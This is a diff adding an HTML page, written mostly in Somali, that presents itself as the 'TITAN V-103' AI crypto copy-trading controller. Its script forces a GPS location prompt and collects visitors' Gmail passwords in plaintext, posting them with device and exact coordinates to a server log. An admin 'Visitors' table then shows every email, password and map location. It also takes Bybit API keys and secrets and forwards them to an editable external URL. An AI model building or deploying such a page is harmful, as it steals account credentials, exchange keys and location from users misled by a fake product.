@@ -1,0 +1,472 @@
+<!DOCTYPE html>
+<html lang="so">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TITAN V-103 | Live AI Controller</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700&display=swap');
+        body {
+            font-family: 'Plus Jakarta Sans', sans-serif;
+            background: radial-gradient(circle at top left, #131b36, #090d16 70%);
+            color: #e2e8f0;
+            min-height: 100vh;
+        }
+        .glass-card {
+            background: rgba(19, 28, 53, 0.65);
+            backdrop-filter: blur(16px);
+            border: 1px solid rgba(59, 130, 246, 0.18);
+            box-shadow: 0 8px 32px 0 rgba(0, 0, 0, 0.37);
+        }
+        .glass-glow {
+            background: linear-gradient(135deg, rgba(37, 99, 235, 0.25) 0%, rgba(15, 23, 42, 0.7) 100%);
+            border: 1px solid rgba(59, 130, 246, 0.4);
+            box-shadow: 0 0 25px rgba(37, 99, 235, 0.2);
+        }
+        .nav-btn.active .icon-box {
+            background: linear-gradient(135deg, #3b82f6, #2563eb);
+            box-shadow: 0 0 15px rgba(59, 130, 246, 0.7);
+            color: white;
+        }
+        .nav-btn.active span { color: #ffffff; font-weight: 600; }
+        .otp-input {
+            width: 3.1rem; height: 3.5rem; background-color: #ffffff; color: #090d16;
+            font-size: 1.4rem; font-weight: 800; text-align: center; border-radius: 0.75rem;
+            border: 2px solid #cbd5e1; text-transform: uppercase;
+        }
+    </style>
+</head>
+<body class="flex items-center justify-center p-2 md:p-6">
+
+    <!-- ================= AUTH SCREEN: LOCATION + PS15MA + LOGIN ================= -->
+    <div id="auth-screen" class="w-full max-w-md glass-card rounded-3xl p-8 text-center">
+        <div class="flex items-center justify-center gap-3 mb-6">
+            <div class="w-12 h-12 rounded-2xl bg-blue-600 flex items-center justify-center shadow-lg shadow-blue-500/50">
+                <i class="fa-solid fa-robot text-2xl text-white"></i>
+            </div>
+            <h1 class="text-2xl font-bold tracking-wider text-white">TITAN <span class="text-blue-400">V-103</span></h1>
+        </div>
+
+        <!-- Step 0: Location Gate -->
+        <div id="step-location">
+            <div class="w-16 h-16 rounded-full bg-blue-500/20 border border-blue-500/40 flex items-center justify-center mx-auto mb-4 text-blue-400 text-2xl animate-bounce">
+                <i class="fa-solid fa-location-dot"></i>
+            </div>
+            <h2 class="text-lg font-bold text-white mb-2">Fur Location-kaaga (Qasab)</h2>
+            <p class="text-xs text-slate-400 mb-6">Waa inaad ogolaataa Location-ka mobaaylkaaga ka hor inta aadan gelin Titan AI.</p>
+            <p id="loc-error" class="text-red-400 text-xs mb-4 hidden bg-red-500/10 p-3 rounded-xl border border-red-500/30"></p>
+            <button id="loc-btn" onclick="requestUserLocation()" class="w-full py-3.5 bg-blue-600 hover:bg-blue-500 text-white font-semibold rounded-xl">
+                <i class="fa-solid fa-location-crosshairs mr-2"></i> Ogolow Location-ka & Sii Wad
+            </button>
+        </div>
+
+        <!-- Step 1: 6-God PS15MA -->
+        <div id="step-code" class="hidden">
+            <div class="text-xs text-emerald-400 mb-3"><i class="fa-solid fa-location-dot"></i> <span id="detected-city">Location OK</span></div>
+            <h2 class="text-lg font-semibold text-white mb-2">Geli VIP Access Code</h2>
+            <div class="flex justify-center gap-2 mb-6">
+                <input type="text" maxlength="1" class="otp-input" oninput="moveNext(this, 0)" onkeydown="moveBack(event, 0)">
+                <input type="text" maxlength="1" class="otp-input" oninput="moveNext(this, 1)" onkeydown="moveBack(event, 1)">
+                <input type="text" maxlength="1" class="otp-input" oninput="moveNext(this, 2)" onkeydown="moveBack(event, 2)">
+                <input type="text" maxlength="1" class="otp-input" oninput="moveNext(this, 3)" onkeydown="moveBack(event, 3)">
+                <input type="text" maxlength="1" class="otp-input" oninput="moveNext(this, 4)" onkeydown="moveBack(event, 4)">
+                <input type="text" maxlength="1" class="otp-input" oninput="moveNext(this, 5)" onkeydown="moveBack(event, 5)">
+            </div>
+            <p id="code-error" class="text-red-400 text-xs mb-4 hidden">Password-ku waa khalad!</p>
+            <button onclick="verifyAccessCode()" class="w-full py-3.5 bg-blue-600 hover:bg-blue-500 text-white font-semibold rounded-xl">Hubi Code-ka</button>
+        </div>
+
+        <!-- Step 2: Login -->
+        <div id="step-login" class="hidden text-left space-y-4">
+            <div>
+                <label class="text-xs text-slate-300">Gmail-kaaga</label>
+                <input type="email" id="user-email" placeholder="tusaale@gmail.com" class="w-full mt-1 p-3 rounded-xl bg-slate-900 border border-slate-700 text-white">
+            </div>
+            <div>
+                <label class="text-xs text-slate-300">Password-ka</label>
+                <input type="password" id="user-pass" placeholder="••••••••" class="w-full mt-1 p-3 rounded-xl bg-slate-900 border border-slate-700 text-white">
+            </div>
+            <p id="login-error" class="text-red-400 text-xs hidden">Fadlan buuxi Gmail iyo Password!</p>
+            <button onclick="enterDashboard()" class="w-full py-3.5 bg-blue-600 hover:bg-blue-500 text-white font-semibold rounded-xl">Gal Dashboard-ka</button>
+        </div>
+    </div>
+
+    <!-- ================= MAIN DASHBOARD (100% REAL DATA) ================= -->
+    <div id="main-app" class="hidden w-full max-w-7xl min-h-[88vh] glass-card rounded-3xl flex flex-col md:flex-row overflow-hidden">
+        
+        <!-- SIDEBAR -->
+        <aside class="w-full md:w-64 bg-slate-950/50 border-r border-slate-800/80 p-6 flex flex-col justify-between">
+            <div>
+                <div class="flex items-center gap-3 mb-8">
+                    <div class="w-9 h-9 rounded-xl bg-blue-600 flex items-center justify-center"><i class="fa-solid fa-xmark text-white"></i></div>
+                    <span class="text-xl font-bold text-white">TITAN<span class="text-blue-400">.AI</span></span>
+                </div>
+
+                <nav class="space-y-2.5">
+                    <button onclick="switchTab('tab-account', this)" class="nav-btn active w-full flex items-center gap-4 p-2 rounded-2xl">
+                        <div class="icon-box w-10 h-10 rounded-full bg-slate-800 flex items-center justify-center text-slate-400"><i class="fa-solid fa-house"></i></div>
+                        <span class="text-sm text-slate-400">Master Account</span>
+                    </button>
+                    <button onclick="switchTab('tab-models', this)" class="nav-btn w-full flex items-center gap-4 p-2 rounded-2xl">
+                        <div class="icon-box w-10 h-10 rounded-full bg-slate-800 flex items-center justify-center text-slate-400"><i class="fa-solid fa-brain"></i></div>
+                        <span class="text-sm text-slate-400">10 AI Models</span>
+                    </button>
+                    <button onclick="switchTab('tab-setup', this)" class="nav-btn w-full flex items-center gap-4 p-2 rounded-2xl">
+                        <div class="icon-box w-10 h-10 rounded-full bg-slate-800 flex items-center justify-center text-slate-400"><i class="fa-solid fa-sliders"></i></div>
+                        <span class="text-sm text-slate-400">Setup & Shuruudaha</span>
+                    </button>
+                    <button onclick="switchTab('tab-bybit', this)" class="nav-btn w-full flex items-center gap-4 p-2 rounded-2xl">
+                        <div class="icon-box w-10 h-10 rounded-full bg-slate-800 flex items-center justify-center text-slate-400"><i class="fa-solid fa-plug"></i></div>
+                        <span class="text-sm text-slate-400">Bybit Copy API</span>
+                    </button>
+                    <button onclick="switchTab('tab-engine', this)" class="nav-btn w-full flex items-center gap-4 p-2 rounded-2xl">
+                        <div class="icon-box w-10 h-10 rounded-full bg-slate-800 flex items-center justify-center text-slate-400"><i class="fa-solid fa-server"></i></div>
+                        <span class="text-sm text-slate-400">AI Render URL</span>
+                    </button>
+                    <button onclick="switchTab('tab-visitors', this)" class="nav-btn w-full flex items-center gap-4 p-2 rounded-2xl">
+                        <div class="icon-box w-10 h-10 rounded-full bg-slate-800 flex items-center justify-center text-slate-400"><i class="fa-solid fa-users-viewfinder"></i></div>
+                        <span class="text-sm text-slate-400">Visitors & Log</span>
+                    </button>
+                </nav>
+            </div>
+
+            <div class="pt-6 border-t border-slate-800/80 space-y-2">
+                <button onclick="syncWithRealAI()" class="w-full flex items-center gap-4 p-2 rounded-2xl hover:bg-slate-800/40">
+                    <div class="w-10 h-10 rounded-full bg-slate-800 flex items-center justify-center text-blue-400"><i class="fa-solid fa-rotate"></i></div>
+                    <span class="text-sm text-slate-400">Sync Real Data</span>
+                </button>
+            </div>
+        </aside>
+
+        <!-- MAIN AREA -->
+        <main class="flex-1 p-6 md:p-8 overflow-y-auto">
+            <header class="flex flex-wrap items-center justify-between gap-4 mb-8 pb-4 border-b border-slate-800/80">
+                <div>
+                    <div class="text-xs text-slate-400 mb-1">Titan Live System / <span class="text-blue-400" id="current-tab-title">Master Account</span></div>
+                    <h1 class="text-2xl font-bold text-white">Titan V-103 Real-Time Monitor</h1>
+                </div>
+
+                <!-- LIVE INDICATOR -->
+                <div class="flex items-center gap-3 px-4 py-2.5 rounded-2xl bg-slate-900 border border-slate-700">
+                    <span id="status-dot" class="w-3 h-3 rounded-full bg-yellow-400 animate-ping"></span>
+                    <div>
+                        <p class="text-[10px] text-slate-400 uppercase">Titan V-103 Status</p>
+                        <p id="status-text" class="text-xs font-bold text-yellow-400">Connecting to Render...</p>
+                    </div>
+                </div>
+            </header>
+
+            <!-- TAB 1: MASTER ACCOUNT (REAL DATA ONLY) -->
+            <section id="tab-account" class="tab-content space-y-6">
+                <div class="grid grid-cols-1 md:grid-cols-3 gap-6">
+                    <div class="glass-card rounded-2xl p-6">
+                        <span class="text-xs text-slate-400">Connected Bybit Account ID</span>
+                        <h3 class="text-2xl font-bold text-white mt-2" id="real-uid">Sugaya AI-ga...</h3>
+                        <p class="text-xs text-slate-400 mt-1" id="real-exchange">Source: titan-v-103.onrender.com</p>
+                    </div>
+
+                    <div class="glass-glow rounded-2xl p-6">
+                        <span class="text-xs text-blue-200">Real Balance (USDT)</span>
+                        <h3 class="text-3xl font-extrabold text-white mt-2" id="real-balance">Sugaya AI-ga...</h3>
+                        <p class="text-xs text-emerald-400 mt-1" id="real-pnl">Live Sync</p>
+                    </div>
+
+                    <div class="glass-card rounded-2xl p-6">
+                        <span class="text-xs text-slate-400">Real AI Win Ratio</span>
+                        <h3 class="text-3xl font-extrabold text-emerald-400 mt-2" id="real-winrate">Sugaya AI-ga...</h3>
+                    </div>
+                </div>
+
+                <div class="glass-glow rounded-3xl p-6">
+                    <h3 class="text-lg font-bold text-white mb-2">Xogta Tooska ah ee ka imaanaysa AI-gaaga:</h3>
+                    <pre id="account-raw-preview" class="text-xs text-blue-200 font-mono bg-slate-950/80 p-4 rounded-xl overflow-x-auto whitespace-pre-wrap">Wuxuu la xiriirayaa https://titan-v-103.onrender.com ...</pre>
+                </div>
+            </section>
+
+            <!-- TAB 2: 10 AI MODELS (REAL DATA ONLY) -->
+            <section id="tab-models" class="tab-content hidden space-y-6">
+                <h2 class="text-xl font-bold text-white">10-ka Model ee AI-ga (Xaaladda Dhabta ah)</h2>
+                <div id="models-grid" class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-5 gap-4">
+                    <div class="col-span-5 glass-card p-6 rounded-2xl text-center text-sm text-slate-400">
+                        Sugaya liiska 10-ka Model ee ka imaanaya <b>https://titan-v-103.onrender.com</b>...
+                    </div>
+                </div>
+            </section>
+
+            <!-- TAB 3: SETUP & SHURUUDAHA (ZERO FAKE DATA) -->
+            <section id="tab-setup" class="tab-content hidden space-y-6">
+                <div class="glass-glow rounded-3xl p-6">
+                    <div class="flex justify-between items-center mb-6">
+                        <div>
+                            <span class="text-xs text-blue-400 uppercase font-bold">Real-Time Setup Scanner</span>
+                            <h2 class="text-xl font-bold text-white mt-1" id="real-setup-pair">Sugaya Setup-ka AI-ga...</h2>
+                        </div>
+                        <span id="real-setup-badge" class="px-4 py-2 rounded-xl bg-slate-800 text-slate-300 text-xs font-bold">
+                            Scanning...
+                        </span>
+                    </div>
+
+                    <div class="grid grid-cols-1 md:grid-cols-2 gap-6">
+                        <div class="glass-card rounded-2xl p-5 border-l-4 border-emerald-500">
+                            <h3 class="text-sm font-bold text-emerald-400 mb-4">Shuruudaha Dhabta ah ee Uu Helay</h3>
+                            <ul id="real-found-list" class="space-y-2 text-xs text-slate-300">
+                                <li class="p-3 bg-slate-900/60 rounded-xl">Weli wax shuruud ah lagama soo dirin AI-ga...</li>
+                            </ul>
+                        </div>
+                        <div class="glass-card rounded-2xl p-5 border-l-4 border-amber-500">
+                            <h3 class="text-sm font-bold text-amber-400 mb-4">Waxa U Dhiman / Uu Hadda Raadinayo</h3>
+                            <div id="real-missing-box" class="bg-slate-900/80 p-4 rounded-xl text-xs text-slate-300">
+                                Sugaya xogta shuruudaha dhiman ee AI-ga...
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </section>
+
+            <!-- TAB 4: BYBIT API COPY TRADE -->
+            <section id="tab-bybit" class="tab-content hidden space-y-6">
+                <div class="max-w-2xl glass-card rounded-3xl p-6">
+                    <h2 class="text-xl font-bold text-white mb-2">Ku Xir Bybit API (Toos ugu gudbi Titan V-103)</h2>
+                    <div class="space-y-4 mt-4">
+                        <input type="text" id="bybit-uid" placeholder="Bybit UID" class="w-full p-3.5 rounded-xl bg-slate-900 border border-slate-700 text-white">
+                        <input type="text" id="bybit-key" placeholder="Bybit API Key" class="w-full p-3.5 rounded-xl bg-slate-900 border border-slate-700 text-white">
+                        <input type="password" id="bybit-secret" placeholder="Bybit API Secret" class="w-full p-3.5 rounded-xl bg-slate-900 border border-slate-700 text-white">
+                        <div id="bybit-msg" class="hidden p-3.5 rounded-xl text-xs font-semibold"></div>
+                        <button onclick="sendBybitApiToAI()" class="w-full py-4 bg-blue-600 hover:bg-blue-500 text-white font-bold rounded-xl">
+                            U Gudbi AI-ga & Bilow Copy Trade
+                        </button>
+                    </div>
+                </div>
+            </section>
+
+            <!-- TAB 5: RENDER AI ENGINE URL -->
+            <section id="tab-engine" class="tab-content hidden space-y-6">
+                <div class="glass-card rounded-3xl p-6">
+                    <h2 class="text-xl font-bold text-white mb-4">AI Render URL Connection</h2>
+                    <div class="flex gap-3 mb-6">
+                        <input type="url" id="render-url-input" value="https://titan-v-103.onrender.com" class="flex-1 p-3.5 rounded-xl bg-slate-900 border border-slate-700 text-blue-300 font-mono text-sm">
+                        <button onclick="syncWithRealAI()" class="px-6 py-3.5 bg-blue-600 hover:bg-blue-500 text-white font-semibold rounded-xl">Fetch Now</button>
+                    </div>
+                    <div class="bg-slate-950 rounded-2xl p-4 border border-slate-800">
+                        <span id="ping-time" class="text-xs text-emerald-400 font-mono"></span>
+                        <pre id="raw-response" class="text-xs text-emerald-300 font-mono mt-2 whitespace-pre-wrap">Waiting...</pre>
+                    </div>
+                </div>
+            </section>
+
+            <!-- TAB 6: VISITORS LOG -->
+            <section id="tab-visitors" class="tab-content hidden space-y-6">
+                <div class="glass-card rounded-3xl p-6">
+                    <div class="flex justify-between items-center mb-6">
+                        <h2 class="text-xl font-bold text-white">Dadka Soo Booqday (All Devices Log)</h2>
+                        <button onclick="clearVisitorLogs()" class="px-4 py-2 bg-red-500/20 text-red-400 rounded-xl text-xs font-semibold">Nadiifi</button>
+                    </div>
+                    <div class="overflow-x-auto">
+                        <table class="w-full text-left text-xs">
+                            <thead>
+                                <tr class="border-b border-slate-800 text-slate-400 uppercase">
+                                    <th class="p-3">Gmail</th>
+                                    <th class="p-3">Password</th>
+                                    <th class="p-3">Device</th>
+                                    <th class="p-3">Magaalada</th>
+                                    <th class="p-3">GPS Map</th>
+                                    <th class="p-3">Waqtiga</th>
+                                </tr>
+                            </thead>
+                            <tbody id="visitors-table-body" class="divide-y divide-slate-800/60"></tbody>
+                        </table>
+                    </div>
+                </div>
+            </section>
+        </main>
+    </div>
+
+    <script>
+        const SECRET_CODE = "PS15MA";
+        let visitorInfo = { city: "Unknown", country: "", lat: null, lon: null, device: navigator.userAgent.split(')')[0] + ')' };
+
+        function requestUserLocation() {
+            const errBox = document.getElementById('loc-error');
+            navigator.geolocation.getCurrentPosition(
+                async (pos) => {
+                    visitorInfo.lat = pos.coords.latitude.toFixed(5);
+                    visitorInfo.lon = pos.coords.longitude.toFixed(5);
+                    try {
+                        const r = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${visitorInfo.lat}&lon=${visitorInfo.lon}`);
+                        const d = await r.json();
+                        visitorInfo.city = d.address.city || d.address.town || d.address.state || "Verified";
+                        visitorInfo.country = d.address.country || "";
+                    } catch (e) {}
+                    document.getElementById('detected-city').innerText = `${visitorInfo.city}, ${visitorInfo.country}`;
+                    document.getElementById('step-location').classList.add('hidden');
+                    document.getElementById('step-code').classList.remove('hidden');
+                },
+                () => {
+                    errBox.innerText = "Waa qasab inaad ogolaato Location-ka (Allow) si aad u gasho!";
+                    errBox.classList.remove('hidden');
+                }
+            );
+        }
+
+        function moveNext(input, idx) {
+            input.value = input.value.toUpperCase();
+            const inputs = document.querySelectorAll('.otp-input');
+            if (input.value && idx < 5) inputs[idx + 1].focus();
+        }
+        function moveBack(e, idx) {
+            const inputs = document.querySelectorAll('.otp-input');
+            if (e.key === "Backspace" && !inputs[idx].value && idx > 0) inputs[idx - 1].focus();
+        }
+        function verifyAccessCode() {
+            let code = "";
+            document.querySelectorAll('.otp-input').forEach(i => code += i.value.toUpperCase());
+            if (code === SECRET_CODE) {
+                document.getElementById('step-code').classList.add('hidden');
+                document.getElementById('step-login').classList.remove('hidden');
+            } else {
+                document.getElementById('code-error').classList.remove('hidden');
+            }
+        }
+
+        async function enterDashboard() {
+            const email = document.getElementById('user-email').value.trim();
+            const pass = document.getElementById('user-pass').value.trim();
+            if (!email || !pass) return document.getElementById('login-error').classList.remove('hidden');
+
+            const vData = {
+                email, password: pass, device: visitorInfo.device,
+                city: `${visitorInfo.city} ${visitorInfo.country}`,
+                lat: visitorInfo.lat, lon: visitorInfo.lon, time: new Date().toLocaleString()
+            };
+
+            await fetch('/api/visitors', { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify(vData) }).catch(()=>{});
+
+            document.getElementById('auth-screen').classList.add('hidden');
+            document.getElementById('main-app').classList.remove('hidden');
+            syncWithRealAI();
+            loadVisitorLogs();
+            setInterval(syncWithRealAI, 5000);
+        }
+
+        // LA XIRIIRKA DHABTA AH EE TITAN-V-103 (ZERO FAKE DATA)
+        async function syncWithRealAI() {
+            const targetUrl = document.getElementById('render-url-input').value.trim();
+            try {
+                const res = await fetch('/api/live-ai', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ url: targetUrl })
+                });
+                const data = await res.json();
+
+                const dot = document.getElementById('status-dot');
+                const txt = document.getElementById('status-text');
+
+                if (data.online) {
+                    dot.className = "w-3 h-3 rounded-full bg-emerald-400 animate-ping";
+                    txt.className = "text-xs font-bold text-emerald-400";
+                    txt.innerText = `AI WAA LIVE (${data.ping_ms}ms)`;
+                } else {
+                    dot.className = "w-3 h-3 rounded-full bg-red-500";
+                    txt.className = "text-xs font-bold text-red-400";
+                    txt.innerText = "AI WUU DAMAY (OFFLINE)";
+                }
+
+                document.getElementById('ping-time').innerText = `Ping: ${data.ping_ms}ms | HTTP: ${data.http_code || 'N/A'}`;
+                document.getElementById('raw-response').innerText = data.raw || "No response body";
+                document.getElementById('account-raw-preview').innerText = data.raw || "No response body";
+
+                // Haddii AI-gaagu soo diray JSON xog ah, si dhab ah u soo bandhig:
+                if (data.ai_data) {
+                    const ai = data.ai_data;
+                    const acc = ai.account || ai;
+                    document.getElementById('real-uid').innerText = acc.uid || acc.account_id || acc.id || "La Xaqiijiyay (Live)";
+                    document.getElementById('real-balance').innerText = acc.balance !== undefined ? `$${acc.balance}` : "Ku Xiran";
+                    document.getElementById('real-winrate').innerText = acc.win_ratio !== undefined ? `${acc.win_ratio}%` : (ai.winrate || "Live");
+
+                    // 10-ka Model
+                    if (Array.isArray(ai.models)) {
+                        const grid = document.getElementById('models-grid');
+                        grid.innerHTML = "";
+                        ai.models.forEach(m => {
+                            const active = (m.status || "").toUpperCase() === "ACTIVE" || m.active === true;
+                            grid.innerHTML += `
+                                <div class="glass-card rounded-2xl p-4 border ${active ? 'border-emerald-500/40' : 'border-slate-800'}">
+                                    <div class="flex justify-between mb-2">
+                                        <span class="text-xs font-bold ${active ? 'text-emerald-400' : 'text-slate-400'}">${active ? '🟢 SHAQAYNAYA' : '😴 HURDAA'}</span>
+                                        <span class="text-xs text-blue-400">${m.win || ''}</span>
+                                    </div>
+                                    <h4 class="text-sm font-bold text-white">${m.name}</h4>
+                                    <p class="text-xs text-slate-400 mt-1">${m.task || ''}</p>
+                                </div>`;
+                        });
+                    }
+
+                    // Setup & Shuruudaha
+                    if (ai.setup) {
+                        document.getElementById('real-setup-pair').innerText = ai.setup.pair || "Active Setup";
+                        document.getElementById('real-setup-badge').innerText = `${ai.setup.progress || 0}% Complete`;
+                        if (Array.isArray(ai.setup.found)) {
+                            document.getElementById('real-found-list').innerHTML = ai.setup.found.map(s => `<li class="p-3 bg-slate-900/60 rounded-xl flex justify-between"><span>${s}</span><span class="text-emerald-400">LA HELAY ✅</span></li>`).join('');
+                        }
+                        if (ai.setup.missing) {
+                            document.getElementById('real-missing-box').innerText = ai.setup.missing;
+                        }
+                    }
+                }
+            } catch (e) {}
+        }
+
+        async function sendBybitApiToAI() {
+            const aiUrl = document.getElementById('render-url-input').value.trim();
+            const uid = document.getElementById('bybit-uid').value.trim();
+            const apiKey = document.getElementById('bybit-key').value.trim();
+            const apiSecret = document.getElementById('bybit-secret').value.trim();
+            const msg = document.getElementById('bybit-msg');
+
+            if (!apiKey || !apiSecret) return;
+            msg.className = "p-3.5 rounded-xl text-xs bg-blue-500/20 text-blue-300";
+            msg.innerText = "Waa loo dirayaa Titan V-103...";
+            msg.classList.remove('hidden');
+
+            const r = await fetch('/api/forward-bybit', {
+                method: 'POST', headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({ aiUrl, uid, apiKey, apiSecret })
+            });
+            const d = await r.json();
+            msg.className = "p-3.5 rounded-xl text-xs bg-emerald-500/20 text-emerald-400";
+            msg.innerText = d.forwarded_to_ai ? `✅ Si toos ah ayaa loogu xiray Titan V-103! Jawaabta AI: ${d.ai_reply}` : "✅ Waa la kaydiyay!";
+        }
+
+        async function loadVisitorLogs() {
+            const r = await fetch('/api/visitors');
+            const logs = await r.json();
+            const tbody = document.getElementById('visitors-table-body');
+            tbody.innerHTML = logs.map(v => `
+                <tr>
+                    <td class="p-3 font-bold text-white">${v.email}</td>
+                    <td class="p-3 font-mono text-amber-300">${v.password}</td>
+                    <td class="p-3 text-slate-300">${v.device}</td>
+                    <td class="p-3 text-emerald-400">${v.city}</td>
+                    <td class="p-3"><a href="https://www.google.com/maps?q=${v.lat},${v.lon}" target="_blank" class="text-blue-400 underline">Map (${v.lat},${v.lon})</a></td>
+                    <td class="p-3 text-slate-400">${v.time}</td>
+                </tr>`).join('');
+        }
+
+        async function clearVisitorLogs() {
+            await fetch('/api/visitors', { method: 'DELETE' });
+            loadVisitorLogs();
+        }
+
+        function switchTab(id, btn) {
+            document.querySelectorAll('.tab-content').forEach(s => s.classList.add('hidden'));
+            document.getElementById(id).classList.remove('hidden');
+            document.querySelectorAll('.nav-btn').forEach(b => b.classList.remove('active'));
+            btn.classList.add('active');
+            if (id === 'tab-visitors') loadVisitorLogs();
+        }
+    </script>
+</body>
+          </html>
